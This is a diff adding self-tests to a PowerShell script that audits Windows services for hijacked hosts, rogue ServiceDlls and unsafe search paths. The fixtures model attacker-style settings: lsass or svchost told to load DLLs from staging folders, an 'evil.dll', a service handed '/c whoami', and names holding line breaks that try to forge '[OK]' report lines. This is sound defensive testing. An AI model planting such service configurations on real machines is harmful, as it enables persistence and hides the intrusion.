+        T 'Service DLL: a file at a measured DLL''s place but built under another name is listed, never [OK]' ($svr.Sev -eq 'OK' -and [string]$svr.Lines[0] -cmatch '^\[INFO\] .*not a service DLL this check has on record') ([string]$svr.Lines[0])
+        # A service its group lists, told -s another name or handed more:
+        # not Windows' form, so graded as svchost itself.
+        $svr = SvcRep @((Svc 'Appinfo' '%SystemRoot%\system32\svchost.exe -k netsvcs -p -s Other' 32 3 '%SystemRoot%\System32\appinfo.dll'))
+        T 'Service: svchost told -s another service''s name is not the shared host''s form, even for a service its group lists' ($svr.Sev -eq 'WARNING' -and [string]$svr.Lines[0] -cmatch 'svchost\.exe, a Microsoft program this check knows no service use for') ([string]$svr.Lines[0])
+        $svr = SvcRep @((Svc 'Appinfo' '%SystemRoot%\system32\svchost.exe -k netsvcs -p -x' 32 3 '%SystemRoot%\System32\appinfo.dll'))
+        T 'Service: svchost handed anything after its group and switches is not the shared host''s form, even for a service its group lists' ($svr.Sev -eq 'WARNING' -and [string]$svr.Lines[0] -cmatch 'svchost\.exe, a Microsoft program this check knows no service use for') ([string]$svr.Lines[0])
+
+        # lsass itself not what it should be AND told to load a DLL from a
+        # staging folder: the worse verdict wins, and both are said.
+        Add-File 'C:\Windows\System32\lsass.exe' 'unsigned'
+        $svr = SvcRep @((Svc 'dzlsa2' '%SystemRoot%\system32\lsass.exe' 32 3 'C:\Users\Public\v.dll'))
+        Add-File 'C:\Windows\System32\lsass.exe' 'ms'
+        T 'Service: when lsass''s own line is raised and its DLL is worse, the DLL''s severity wins' ($svr.Sev -eq 'CRITICAL' -and [string]$svr.Lines[0] -cmatch '^\[CRITICAL\] .*staging path') ([string]$svr.Lines[0])
+        Add-File 'C:\Windows\System32\lsass.exe' 'unsigned'
+        $svr = SvcRep @((Svc 'dzlsa3' '%SystemRoot%\system32\lsass.exe' 32 3 '%SystemRoot%\System32\vendor.dll'))
+        Add-File 'C:\Windows\System32\lsass.exe' 'ms'
+        T 'Service: when lsass''s own line and its DLL are both raised, both are said on the service''s line' ($svr.Sev -eq 'WARNING' -and [string]$svr.Lines[0] -cmatch 'not validly signed.* \[WARNING\] .*lsass\.exe') ([string]$svr.Lines[0])
+
+        # lsass.exe hosts services by ServiceDll too (measured: EFS, KeyIso,
+        # LocalKdc, Netlogon, VaultSvc); SamSs runs in it with none.
+        Add-File 'C:\Windows\System32\lsass.exe' 'ms'
+        Add-File 'C:\Windows\System32\vaultsvc.dll' 'ms'
+        $svr = SvcRep @((Svc 'VaultSvc' '%SystemRoot%\system32\lsass.exe' 32 3 'C:\Windows\System32\vaultsvc.dll' 'ExpandString' 'String'))
+        T 'Service: a service lsass.exe hosts is graded by its DLL too -- Windows'' own measured DLL is [OK], naming lsass' ($svr.Sev -eq 'OK' -and [string]$svr.Lines[0] -cmatch "^\[OK\] Service 'VaultSvc': C:\\Windows\\System32\\vaultsvc\.dll \(signed by Microsoft Windows\), loaded by lsass\.exe") ([string]$svr.Lines[0])
+        $svr = SvcRep @((Svc 'SamSs' '%SystemRoot%\system32\lsass.exe' 32 2 '' 'ExpandString' ''))
+        T 'Service: lsass.exe with no ServiceDll value is lsass''s own service, [OK] by its line' ($svr.Sev -eq 'OK' -and [string]$svr.Lines[0] -cmatch "^\[OK\] Service 'SamSs'") ([string]$svr.Lines[0])
+        $svr = SvcRep @((Svc 'VaultSvc' '%SystemRoot%\system32\lsass.exe' 32 3 'C:\Users\Public\v.dll'))
+        T 'Service: lsass.exe told to load a DLL from a staging path is CRITICAL, though its own line is Windows''' ($svr.Sev -eq 'CRITICAL' -and [string]$svr.Lines[0] -cmatch 'service host \(lsass\.exe\) load a DLL from a staging path') ([string]$svr.Lines[0])
+        $svr = SvcRep @((Svc 'VaultSvc' '%SystemRoot%\system32\lsass.exe' 32 3 '%SystemRoot%\System32\vendor.dll'))
+        T 'Service: lsass.exe told to load another vendor''s DLL is a WARNING' ($svr.Sev -eq 'WARNING') ([string]$svr.Lines[0])
+        $svr = SvcRep @((Svc 'dzlsa' 'C:\ProgramData\dz\agent.exe' 32 3 'C:\Users\Public\v.dll'))
+        T 'Service: a ServiceDll beside a program that is not a Windows service host is not what runs: the program is graded' ($svr.Sev -eq 'WARNING' -and [string]$svr.Lines[0] -cmatch 'agent\.exe') ([string]$svr.Lines[0])
+
+        # MSIX: a package Windows lists as Store- or System-signed (the live
+        # reader hands the judgement that signer) is another vendor's program.
+        Add-File 'C:\Program Files\WindowsApps\Intel.Gfx_1.0_x64__8j3e\svc.exe' 'vendor'
+        $script:disk[(Get-AsciiFold 'C:\Program Files\WindowsApps\Intel.Gfx_1.0_x64__8j3e\svc.exe')].CN = 'MSIX package Intel.Gfx_1.0_x64__8j3e, signed (Store)'
+        $svr = SvcRep @((Svc 'dzstore' '"C:\Program Files\WindowsApps\Intel.Gfx_1.0_x64__8j3e\svc.exe"'))
+        T 'Service: a program in a Store-signed MSIX package, handed nothing, is listed as another vendor''s (the benign corpus'' [svc-msix-catalog-signed])' ($svr.Sev -eq 'OK' -and [string]$svr.Lines[0] -cmatch "^\[INFO\] Service 'dzstore' runs .*MSIX package \S+, signed \(Store\)\), another vendor's program handed nothing but plain switches") ([string]$svr.Lines[0])
+        $svr = SvcRep @((Svc 'dzstore' '"C:\Program Files\WindowsApps\Intel.Gfx_1.0_x64__8j3e\svc.exe" --config C:\ProgramData\dz\x.cfg'))
+        T 'Service: the same program handed a path is a WARNING' ($svr.Sev -eq 'WARNING' -and [string]$svr.Lines[0] -cmatch 'something this check cannot account for') ([string]$svr.Lines[0])
+
+        # MSIX: a package only an administrator can look up.
+        Add-File 'C:\Program Files\WindowsApps\Pkg_1.0_x64__abc\svc.exe' 'msixdefer'
+        $svr = SvcRep @((Svc 'dzmsix' '"C:\Program Files\WindowsApps\Pkg_1.0_x64__abc\svc.exe"')) $false
+        T 'Service: on a standard-user token, a program in an MSIX package the token cannot look up is a counted deferral, never a row' ($svr.Sev -eq 'OK' -and $svr.Deferred -eq 1 -and @($svr.Lines | Where-Object { $_ -cmatch '^\[DEFERRED - ADMIN REQUIRED\] Services: 1 service\(s\) run a program inside an MSIX package .*dzmsix' }).Count -eq 1 -and @($svr.Lines | Where-Object { $_ -cmatch "Service 'dzmsix'" }).Count -eq 0) (@($svr.Lines) -join ' | ')
+        $svr = SvcRep @((Svc 'dzmsix' '"C:\Program Files\WindowsApps\Pkg_1.0_x64__abc\svc.exe"')) $true
+        T 'Service: the same unresolved package on an administrator''s token is raised' ($svr.Sev -eq 'WARNING') ([string]$svr.Lines[0])
+        $svr = SvcRep @((Svc 'dzmsix' '"C:\Program Files\WindowsApps\Pkg_1.0_x64__abc\svc.exe" /c whoami')) $false
+        T 'Service: an MSIX program handed a non-switch argument is not deferred, even on a standard-user token' ($svr.Sev -eq 'WARNING' -and $svr.Deferred -eq 0 -and @($svr.Lines | Where-Object { $_ -cmatch "^\[WARNING\] Service 'dzmsix'" }).Count -eq 1) (@($svr.Lines) -join ' | ')
+
+        # Variables are the machine's, never this account's. A user's own
+        # variable can point a name anywhere, %SystemRoot% included.
+        $savedFoo = $env:DZMACHINE; $savedBar = $env:DZUSERONLY
+        $env:DZMACHINE = 'C:\Windows\System32'; $env:DZUSERONLY = 'C:\Windows\System32'
+        $svcGroups['netsvcs'] = @($svcGroups['netsvcs']) + @('dzenv3')
+        $svr = SvcOne 'dzenv1' '%DZMACHINE%\spoolsv.exe'
+        T 'Service: a %variable% is filled in from the machine''s environment, not the auditing user''s (the user''s points at System32, the machine''s at ProgramData)' ($svr.Sev -eq 'WARNING' -and [string]$svr.Lines[0] -cmatch 'C:\\ProgramData\\dz\\spoolsv\.exe') ([string]$svr.Lines[0])
+        $svr = SvcOne 'dzenv2' '%DZUSERONLY%\spoolsv.exe'
+        T 'Service: a %variable% only this account defines is a WARNING -- what Windows starts is not something this check can tell' ($svr.Sev -eq 'WARNING' -and [string]$svr.Lines[0] -cmatch "variable the machine's environment does not define \(or defines twice\): %DZUSERONLY% --") ([string]$svr.Lines[0])
+        $svr = SvcRep @((Svc 'dzenv3' '%SystemRoot%\system32\svchost.exe -k netsvcs -p' 32 2 '%DZUSERONLY%\appinfo.dll'))
+        T 'Service DLL: a ServiceDll holding a variable only this account defines is a WARNING' ($svr.Sev -eq 'WARNING' -and [string]$svr.Lines[0] -cmatch "variable the machine's environment does not define") ([string]$svr.Lines[0])
+        $env:DZMACHINE = $savedFoo; $env:DZUSERONLY = $savedBar
+        # What the door refused is never opened afterwards (the when-line).
+        $svcGroups['netsvcs'] = @($svcGroups['netsvcs']) + @('dzd9')
+        $svr = SvcDll 'dzd9' '\\192.0.2.9\share\x.dll'
+        T 'Service DLL: a DLL on a share is handed to nothing that opens files (the row carries no file for the when-line)' (@($svr.Hits).Count -eq 1 -and ([string]@($svr.Hits)[0].File).Length -eq 0) (@($svr.Hits | ForEach-Object { [string]$_.File }) -join ', ')
+        # A per-user instance that carries its own DLL is graded.
+        $svr = SvcRep @((Svc 'Appinfo' '%SystemRoot%\system32\svchost.exe -k netsvcs -p' 96 3 '%SystemRoot%\System32\appinfo.dll'), (Svc 'Appinfo_dz1' 'C:\Windows\system32\svchost.exe -k netsvcs -p' 224 3 'C:\Users\Public\x.dll'))
+        T 'Service: a per-user instance carrying a ServiceDll of its own is graded, never counted under its template' ($svr.Sev -eq 'CRITICAL' -and @($svr.Lines | Where-Object { $_ -cmatch "^\[CRITICAL\] Service 'Appinfo_dz1'" }).Count -eq 1) (@($svr.Lines) -join ' | ')
+        # A Windows program the table does not hold (the owner's rule).
+        Add-File 'C:\Windows\System32\wbengine.exe' 'ms'
+        Add-File 'C:\Windows\System32\dzcopy.exe' 'ms' '' 'cmd.exe'
+        $svr = SvcOne 'wbengine' '"%SystemRoot%\system32\wbengine.exe"'
+        T 'Service: a Windows program not on the table, built under its own name, handed nothing, is listed, not cleared' ($svr.Sev -eq 'OK' -and [string]$svr.Lines[0] -cmatch "^\[INFO\] Service 'wbengine' runs .*a Windows program built under its own name, in System32, that this check has no record of as a service on a clean Windows, handed nothing:") ([string]$svr.Lines[0])
+        $svr = SvcOne 'wbengine' '"%SystemRoot%\system32\wbengine.exe" -k C:\ProgramData\dz\x'
+        T 'Service: the same program handed anything but plain switches is named' ($svr.Sev -eq 'WARNING') ([string]$svr.Lines[0])
+        $svr = SvcOne 'dzcopy' '%SystemRoot%\system32\dzcopy.exe'
+        T 'Service: a Windows program built under another name than it carries is named, never listed' ($svr.Sev -ne 'OK') ([string]$svr.Lines[0])
+        Add-File 'C:\Program Files\dz\winsvc.exe' 'ms'
+        $svr = SvcOne 'dzmsout' '"C:\Program Files\dz\winsvc.exe"'
+        T 'Service: a Windows-signed program outside the Windows folder is named, never listed as Windows'' own' ($svr.Sev -eq 'WARNING') ([string]$svr.Lines[0])
+        Add-File 'C:\Windows\System32\dzcopy2.exe' 'ms' '' 'wbengine.exe'
+        $svr = SvcOne 'dzcopy2' '%SystemRoot%\system32\dzcopy2.exe'
+        T 'Service: a copy of an ordinary Windows program under another name (not a host) is named, never listed' ($svr.Sev -eq 'WARNING') ([string]$svr.Lines[0])
+        # svchost.exe itself must be Windows' own.
+        Add-File 'C:\Windows\System32\svchost.exe' 'unsigned'
+        $svr = SvcRep @((Svc 'Appinfo' '%SystemRoot%\system32\svchost.exe -k netsvcs -p' 32 3 '%SystemRoot%\System32\appinfo.dll'))
+        Add-File 'C:\Windows\System32\svchost.exe' 'ms'
+        T 'Service: when svchost.exe is not Windows'' own, a shared-host service is not graded by its DLL: the host is named' ($svr.Sev -eq 'WARNING' -and [string]$svr.Lines[0] -cmatch 'svchost\.exe .*not validly signed') ([string]$svr.Lines[0])
+        # lsass, spelled another way.
+        $svr = SvcRep @((Svc 'dzlsa4' 'C:\Windows\System32\.\lsass.exe' 32 3 'C:\Users\Public\v.dll'))
+        T 'Service: lsass spelled with .\ still has the DLL it loads graded' ($svr.Sev -eq 'CRITICAL') ([string]$svr.Lines[0])
+        # A deferral only for the rule it was written for.
+        Add-File 'C:\Program Files\WindowsApps\Pkg_1.0_x64__abc\run.ps1' 'msixdefer'
+        $svr = SvcRep @((Svc 'dzmsix2' '"C:\Program Files\WindowsApps\Pkg_1.0_x64__abc\run.ps1"')) $false
+        T 'Service: a line raised by another rule is never deferred, though the file it names could not be looked up' ($svr.Sev -ne 'OK' -and $svr.Deferred -eq 0) (@($svr.Lines) -join ' | ')
+        $svr = SvcRep @(@{ Name = 'dzmsix3'; State = 'ok'; Error = ''; Type = 16; TypeKind = 'DWord'; Start = 2; Image = '"C:\Program Files\WindowsApps\Pkg_1.0_x64__abc\svc.exe"'; ImageKind = 'ExpandString'; Dll = '%SystemRoot%\System32\appinfo.dll'; DllKind = 'ExpandString'; DllKey = 'C:\ProgramData\dz\gone.dll'; DllKeyKind = 'String' }) $false
+        T 'Service: a line that also names two different ServiceDlls is never deferred, though its program''s package could not be looked up' ($svr.Sev -eq 'WARNING' -and $svr.Deferred -eq 0 -and [string]$svr.Lines[0] -cmatch 'names two different ServiceDlls') (@($svr.Lines) -join ' | ')
+        $svr = SvcOne 'dzdw' '' 2 '' 16 'DWord'
+        T 'Service: an ImagePath stored as a number (no text at all) is named as not text, never as "no program"' ($svr.Sev -eq 'WARNING' -and [string]$svr.Lines[0] -cmatch 'stores what it runs as DWord, not as text') ([string]$svr.Lines[0])
+        # The Type is a number, or the key is named.
+        $svr = SvcRep @((Svc 'dztype' '%SystemRoot%\System32\spoolsv.exe' 16 2 '' 'ExpandString' 'ExpandString' 'ok' 'Binary'))
+        T 'Service: a Type stored as anything but a number is named, never counted away' ($svr.Sev -eq 'WARNING' -and [string]$svr.Lines[0] -cmatch 'stores its Type as Binary') ([string]$svr.Lines[0])
+        # The NT form, stored as plain text.
+        $svr = SvcOne 'Spooler' '\SystemRoot\System32\spoolsv.exe' 2 '' 16 'String'
+        T 'Service: \SystemRoot\ in a plain-text value is named as the NT form, not as a %variable%' ($svr.Sev -eq 'WARNING' -and [string]$svr.Lines[0] -cmatch 'in the form Windows uses for drivers') ([string]$svr.Lines[0])
+        # Leftover % after the machine's variables, and too many variables.
+        $svcEnv['dzpct'] = 'C:\ProgramData\%DZUSERONLY%'
+        $svr = SvcOne 'dzpct' '%DZPCT%\x.exe'
+        T 'Service: a machine variable whose value holds another % is named, never filled in from this account' ($svr.Sev -eq 'WARNING' -and [string]$svr.Lines[0] -cmatch "still holds a % once the machine's variables are filled in") ([string]$svr.Lines[0])
+        $svr = SvcOne 'dzpad' (('%dzmachine%' * 65) + '\x.exe')
+        T 'Service: more variables than any real line holds is named, and the rest is not filled in' ($svr.Sev -eq 'WARNING' -and [string]$svr.Lines[0] -cmatch "more than 64 variables") ([string]$svr.Lines[0])
+        [void]$svcEnv.Remove('dzpct')
+        # A moved Windows program, a launcher, a Windows DLL outside System32.
+        Add-File 'C:\Windows\Help\dz\winsvc2.exe' 'ms'
+        $svr = SvcOne 'dzmoved' '"C:\Windows\Help\dz\winsvc2.exe"'
+        T 'Service: a Windows program in another folder under Windows (a moved copy beside what it loads) is named, never listed' ($svr.Sev -eq 'WARNING') ([string]$svr.Lines[0])
+        Add-File 'C:\Windows\System32\conhost.exe' 'ms'
+        $svr = SvcOne 'dzconhost' '%SystemRoot%\System32\conhost.exe'
+        T 'Service: a console host with no arguments (it starts cmd, which runs its AutoRun) is named, never listed' ($svr.Sev -eq 'WARNING') ([string]$svr.Lines[0])
+        Add-File 'C:\Windows\Help\dz\ms.dll' 'ms'
+        $svcGroups['netsvcs'] = @($svcGroups['netsvcs']) + @('dzd10')
+        $svr = SvcDll 'dzd10' 'C:\Windows\Help\dz\ms.dll'
+        T 'Service DLL: a Windows DLL under the Windows folder but outside System32 is a Windows file moved' ($svr.Sev -eq 'WARNING' -and [string]$svr.Lines[0] -cmatch 'outside System32, a Windows file moved') ([string]$svr.Lines[0])
+        # Instances: only under a real per-user template, with Windows' suffix.
+        $svr = SvcRep @((Svc 'dzdrvt' 'C:\ProgramData\dz\agent.exe' 1 3), (Svc 'dzdrvt_bb7bf' 'C:\ProgramData\dz\agent.exe' 224 3))
+        T 'Service: an instance whose "template" is a driver is graded, never counted away' ($svr.Sev -ne 'OK' -and @($svr.Lines | Where-Object { $_ -cmatch "Service 'dzdrvt_bb7bf'" }).Count -eq 1) (@($svr.Lines) -join ' | ')
+        $svr = SvcRep @((Svc 'dznot' 'C:\ProgramData\dz\agent.exe' 0 3 '' 'ExpandString' 'ExpandString' 'ok' ''), (Svc 'dznot_bb7bf' 'C:\ProgramData\dz\agent.exe' 224 3))
+        T 'Service: an instance whose "template" has no Type is graded, never counted away' ($svr.Sev -ne 'OK' -and @($svr.Lines | Where-Object { $_ -cmatch "Service 'dznot_bb7bf'" }).Count -eq 1) (@($svr.Lines) -join ' | ')
+        $svr = SvcRep @((Svc 'Appinfo' '%SystemRoot%\system32\svchost.exe -k netsvcs -p' 96 3 '%SystemRoot%\System32\appinfo.dll'), (Svc 'Appinfo_zz9' 'C:\Windows\system32\svchost.exe -k netsvcs -p' 224 3))
+        T 'Service: an instance whose suffix is not Windows'' logon-session form (hex) is graded, never counted away' (@($svr.Lines | Where-Object { $_ -cmatch "Service 'Appinfo_zz9'" }).Count -eq 1) (@($svr.Lines) -join ' | ')
+        $svr = SvcRep @((Svc 'Appinfo' '%SystemRoot%\system32\svchost.exe -k netsvcs -p' 96 3 '%SystemRoot%\System32\appinfo.dll'), (Svc 'Appinfo_bb7c0' 'C:\Windows\system32\svchost.exe -k netsvcs -p' 224 3 '%SystemRoot%\System32\appinfo.dll'))
+        T 'Service: an instance carrying a DLL is checked against its group under its template''s name' (@($svr.Lines | Where-Object { $_ -cmatch "^\[OK\] Service 'Appinfo_bb7c0'" }).Count -eq 1) (@($svr.Lines) -join ' | ')
+        $svr = SvcRep @((Svc 'dzgr' '%SystemRoot%\system32\svchost.exe -k netsvcs -p' 96 3 '%SystemRoot%\System32\appinfo.dll'), (Svc 'dzgr_bb7c0' 'C:\Windows\system32\svchost.exe -k netsvcs -p' 224 3 '%SystemRoot%\System32\appinfo.dll'))
+        T 'Service: an instance whose template its group does not list is named' (@($svr.Lines | Where-Object { $_ -cmatch "^\[WARNING\] Service 'dzgr_bb7c0' .*does not include it" }).Count -eq 1) (@($svr.Lines) -join ' | ')
+
+        # Round three: the Windows tier needs nothing handed and a safe
+        # search path; hosts' DLLs; two DLLs; the conflict test.
+        $svr = SvcOne 'wbengine' '"%SystemRoot%\system32\wbengine.exe" /s'
+        T 'Service: a Windows program not on the table handed even a plain switch is named (a switch alone can be the harm)' ($svr.Sev -eq 'WARNING') ([string]$svr.Lines[0])
+        $svcEnv['path'] = 'C:\Windows\system32;C:\ProgramData\dzbin'
+        $svr = SvcOne 'wbengine' '"%SystemRoot%\system32\wbengine.exe"'
+        $svcEnv['path'] = '%SystemRoot%\system32;%SystemRoot%'
+        T 'Service: with a folder a standard user may write to on the machine''s search path, a Windows program not on the table is named, and the line says why' ($svr.Sev -eq 'WARNING' -and [string]$svr.Lines[0] -cmatch 'would be listed as a Windows program, but the machine''s search path holds a folder a standard user may be able to write to \(C:\\ProgramData\\dzbin\)' -and @($svr.Lines | Where-Object { $_ -cmatch '^\[INFO\] Services: the machine''s search path holds a folder a standard user may be able to write to \(C:\\ProgramData\\dzbin\)' }).Count -eq 1) (@($svr.Lines) -join ' | ')
+        Add-File 'C:\Windows\System32\noname.exe' 'ms' '' ''
+        $svr = SvcOne 'dznoname' '%SystemRoot%\system32\noname.exe'
+        T 'Service: a Windows-signed program in System32 that carries no built-in name is named, never listed' ($svr.Sev -eq 'WARNING') ([string]$svr.Lines[0])
+        Add-File 'C:\Windows\System32\userinit.exe' 'ms'
+        $svr = SvcOne 'dzuserinit' '%SystemRoot%\system32\userinit.exe'
+        T 'Service: the sign-in program with no arguments (it runs the logon script and the shell) is named, never listed' ($svr.Sev -eq 'WARNING') ([string]$svr.Lines[0])
+        $svr = SvcRep @((Svc 'dzbare' '%SystemRoot%\system32\svchost.exe' 32 2 'C:\Users\Public\x.dll'))
+        T 'Service: svchost.exe not in Windows'' form still has the DLL it is told to load graded (a staging DLL is CRITICAL)' ($svr.Sev -eq 'CRITICAL') ([string]$svr.Lines[0])
+        $svr = SvcRep @(@{ Name = 'Appinfo'; State = 'ok'; Error = ''; Type = 32; TypeKind = 'DWord'; Start = 3; Image = '%SystemRoot%\system32\svchost.exe -k netsvcs -p'; ImageKind = 'ExpandString'; Dll = '%SystemRoot%\System32\appinfo.dll'; DllKind = 'ExpandString'; DllKey = 'C:\ProgramData\dz\evil.dll'; DllKeyKind = 'String' })
+        T 'Service: the same DLL written two ways (%SystemRoot% under Parameters, C:\Windows on the key) is one DLL, never two' (-not $false -and (Test-SameDll '%SystemRoot%\System32\appinfo.dll' 'ExpandString' 'C:\WINDOWS\system32\.\appinfo.dll' 'String' $svcEnv) -and -not (Test-SameDll '%SystemRoot%\System32\appinfo.dll' 'ExpandString' 'C:\ProgramData\dz\evil.dll' 'String' $svcEnv) -and -not (Test-SameDll '%SystemRoot%\System32\appinfo.dll' 'String' 'C:\Windows\System32\appinfo.dll' 'String' $svcEnv)) ''
+        T 'Service: two different ServiceDlls (under Parameters and on the key) are named, both of them' ($svr.Sev -eq 'WARNING' -and [string]$svr.Lines[0] -cmatch 'names two different ServiceDlls .*evil\.dll') ([string]$svr.Lines[0])
+        $svcEnv['dzpct2'] = 'C:\ProgramData\%DZUSERONLY%'
+        $svcGroups['netsvcs'] = @($svcGroups['netsvcs']) + @('dzd11')
+        $svr = SvcDll 'dzd11' '%DZPCT2%\x.dll'
+        [void]$svcEnv.Remove('dzpct2')
+        T 'Service DLL: a ServiceDll that still holds a % once the machine''s variables are filled in is named' ($svr.Sev -eq 'WARNING' -and [string]$svr.Lines[0] -cmatch 'still holds a %') ([string]$svr.Lines[0])
+        T 'environment: a value written with %SystemRoot% says the same as the folder it names, and a different folder does not' ((Test-SameExpanded '%SystemRoot%' 'C:\Windows\' @{ systemroot = 'C:\Windows' }) -and (Test-SameExpanded '%systemdrive%\ProgramData' 'C:\PROGRAMDATA' @{ systemdrive = 'C:' }) -and -not (Test-SameExpanded '%SystemRoot%' 'C:\Evil' @{ systemroot = 'C:\Windows' })) ''
+
+        # Round four: folders on the search path, two DLLs graded, the merge.
+        T 'search path: a folder is an administrator''s only under the Windows folder or Program Files; one directly under C:\, relative, rooted, forward-slashed, staging or a share is not' ((Test-AdminFolder 'C:\Windows\System32\Wbem' $SR) -and (Test-AdminFolder 'C:\Program Files\Git\cmd\' $SR) -and (Test-AdminFolder '%NOPE%' $SR) -eq $false -and -not (Test-AdminFolder 'C:\Python27' $SR) -and -not (Test-AdminFolder 'C:\Python27\' $SR) -and -not (Test-AdminFolder '..\..\Users\Public' $SR) -and -not (Test-AdminFolder '\Users\Public' $SR) -and -not (Test-AdminFolder 'C:/Users/Public' $SR) -and -not (Test-AdminFolder 'C:\Windows\Temp' $SR) -and -not (Test-AdminFolder 'C:\Windows\Tasks' $SR) -and -not (Test-AdminFolder '\\host\share' $SR) -and -not (Test-AdminFolder '.' $SR) -and (Test-AdminFolder 'C:\Windows\System32\OpenSSH\' $SR) -and (Test-AdminFolder 'C:\Program Files' $SR) -and (Test-AdminFolder '"C:\Program Files (x86)\Common Files\Oracle\Java\javapath"' $SR) -and -not (Test-AdminFolder 'C:\ProgramData\chocolatey\bin' $SR) -and -not (Test-AdminFolder 'D:\Program Files\x' $SR)) ''
+        $svcEnv['path'] = 'C:\Windows\system32;C:\Python27'
+        $svr = SvcOne 'wbengine' '"%SystemRoot%\system32\wbengine.exe"'
+        $svcEnv['path'] = ''
+        $svr2 = SvcOne 'wbengine' '"%SystemRoot%\system32\wbengine.exe"'
+        $svcEnv['path'] = '%SystemRoot%\system32;%SystemRoot%'
+        T 'Service: a folder directly under C:\ on the machine''s search path, or a search path that was not read, means the Windows tier names rather than lists' ($svr.Sev -eq 'WARNING' -and $svr2.Sev -eq 'WARNING' -and @($svr2.Lines | Where-Object { $_ -cmatch '^\[INFO\] Services: .*search path could not be read' }).Count -eq 1 -and [string]$svr2.Lines[0] -cmatch 'would be listed as a Windows program, but the machine''s search path could not be read') ((@($svr.Lines) + @($svr2.Lines)) -join ' | ')
+        $svr = SvcRep @(@{ Name = 'Appinfo'; State = 'ok'; Error = ''; Type = 32; TypeKind = 'DWord'; Start = 3; Image = '%SystemRoot%\system32\svchost.exe -k netsvcs -p'; ImageKind = 'ExpandString'; Dll = 'C:\Users\Public\x.dll'; DllKind = 'String'; DllKey = '%SystemRoot%\System32\appinfo.dll'; DllKeyKind = 'ExpandString' })
+        T 'Service: two different ServiceDlls, one in a staging folder, keep that DLL''s CRITICAL' ($svr.Sev -eq 'CRITICAL' -and [string]$svr.Lines[0] -cmatch '^\[CRITICAL\] .*names two different ServiceDlls') ([string]$svr.Lines[0])
+        $svr = SvcRep @(@{ Name = 'Appinfo'; State = 'ok'; Error = ''; Type = 32; TypeKind = 'DWord'; Start = 3; Image = '%SystemRoot%\system32\svchost.exe -k netsvcs -p'; ImageKind = 'ExpandString'; Dll = '%SystemRoot%\System32\appinfo.dll'; DllKind = 'ExpandString'; DllKey = 'C:\Users\Public\x.dll'; DllKeyKind = 'String' })
+        T 'Service: the staging DLL on the service key (not the one under Parameters svchost is graded by) still makes the line CRITICAL' ($svr.Sev -eq 'CRITICAL' -and [string]$svr.Lines[0] -cmatch '^\[CRITICAL\] .*names two different ServiceDlls.*staging path') ([string]$svr.Lines[0])
+        $svr = SvcRep @(@{ Name = 'dz2dll'; State = 'ok'; Error = ''; Type = 16; TypeKind = 'DWord'; Start = 2; Image = 'C:\Users\Public\x.exe'; ImageKind = 'ExpandString'; Dll = '%SystemRoot%\System32\appinfo.dll'; DllKind = 'ExpandString'; DllKey = '%SystemRoot%\System32\qmgr.dll'; DllKeyKind = 'ExpandString' })
+        T 'Service: two different ServiceDlls never keep the service''s own program from being graded (a staging program stays CRITICAL and is shown)' ($svr.Sev -eq 'CRITICAL' -and [string]$svr.Lines[0] -cmatch '^\[CRITICAL\] .*C:\\Users\\Public\\x\.exe.*names two different ServiceDlls') ([string]$svr.Lines[0])
+        Add-File 'C:\Windows\System32\lsass.exe' 'unsigned'
+        $svr = SvcRep @((Svc 'dzlsa5' '%SystemRoot%\system32\lsass.exe' 32 3 'C:\Users\Public\v.dll'))
+        Add-File 'C:\Windows\System32\lsass.exe' 'ms'
+        T 'Service: when lsass''s own line and its DLL are both raised and the DLL is worse, both are said under the DLL''s severity' ($svr.Sev -eq 'CRITICAL' -and [string]$svr.Lines[0] -cmatch '^\[CRITICAL\] .*not validly signed.* \[CRITICAL\] .*staging path') ([string]$svr.Lines[0])
+
+        # What is counted, never graded; per-user instances; the token.
+        $svr = SvcRep @((Svc 'dzdrv' '\SystemRoot\System32\drivers\dz.sys' 1 3), (Svc 'dzperf' '' 0 -1), (Svc 'Spooler' '%SystemRoot%\System32\spoolsv.exe'))
+        T 'Service: drivers are left to the driver audit and keys with no Type hold no service: both counted in the closing line, neither graded' ($svr.Sev -eq 'OK' -and [string]$svr.Lines[-1] -cmatch '^\[OK\] Services: 1 service\(s\) graded, none raised .*1 driver\(s\) left to the driver audit, 0 per-user instance\(s\) graded under their template, 1 key\(s\) holding no service') ([string]$svr.Lines[-1])
+        $svr = SvcRep @((Svc 'Appinfo' '%SystemRoot%\system32\svchost.exe -k netsvcs -p' 96 3 '%SystemRoot%\System32\appinfo.dll'), (Svc 'Appinfo_bb7bf' 'C:\Windows\system32\svchost.exe -k netsvcs -p' 224 3))
+        T 'Service: a per-user instance running its template''s own line is graded under the template' ($svr.Sev -eq 'OK' -and [string]$svr.Lines[-1] -cmatch '1 per-user instance\(s\) graded under their template') ([string]$svr.Lines[-1])
+        $svr = SvcRep @((Svc 'Appinfo' '%SystemRoot%\system32\svchost.exe -k netsvcs -p' 96 3 '%SystemRoot%\System32\appinfo.dll'), (Svc 'Appinfo_bb7bf' 'C:\ProgramData\dz\agent.exe' 224 3))
+        T 'Service: a per-user instance running something else than its template is graded on its own, and raised' ($svr.Sev -ne 'OK' -and @($svr.Lines | Where-Object { $_ -cmatch "Service 'Appinfo_bb7bf'" }).Count -eq 1) (@($svr.Lines) -join ' | ')
+        $svr = SvcRep @((Svc 'dzhidden' '' 16 2 '' 'ExpandString' 'ExpandString' 'denied')) $false
+        T 'Service: a key a standard-user token may not read is a counted deferral, never a finding and never cleared' ($svr.Sev -eq 'OK' -and $svr.Gap -eq 'OK' -and $svr.Deferred -eq 1 -and @($svr.Lines | Where-Object { $_ -cmatch '^\[DEFERRED - ADMIN REQUIRED\] Services: 1 service key' }).Count -eq 1) (@($svr.Lines) -join ' | ')
+        $svr = SvcRep @((Svc 'dzhidden' '' 16 2 '' 'ExpandString' 'ExpandString' 'denied')) $true
+        T 'Service: the same key refused to an administrator is a raised gap that names it' ($svr.Gap -eq 'WARNING' -and [string]$svr.Lines[0] -cmatch "^\[WARNING\] Service check NOT performed for 'dzhidden'") ([string]$svr.Lines[0])
+        $svr = SvcRep @((Svc "dz`r`n[OK] x" "C:\ProgramData\dz\agent.exe`n[OK] Services: 9 service(s) graded, none raised"))
+        T 'Service: a name or command holding a line break cannot write a report line of its own' (@($svr.Lines | Where-Object { $_ -cmatch "[`r`n]" }).Count -eq 0 -and @($svr.Lines | Where-Object { $_ -cmatch '^\[OK\]' }).Count -eq 0 -and $svr.Sev -ne 'OK') (@($svr.Lines) -join ' | ')
+
     }
     Invoke-Cases
     $firstPass = $script:ran
@@ -3884,12 +4980,14 @@ if ($SelfTest) {
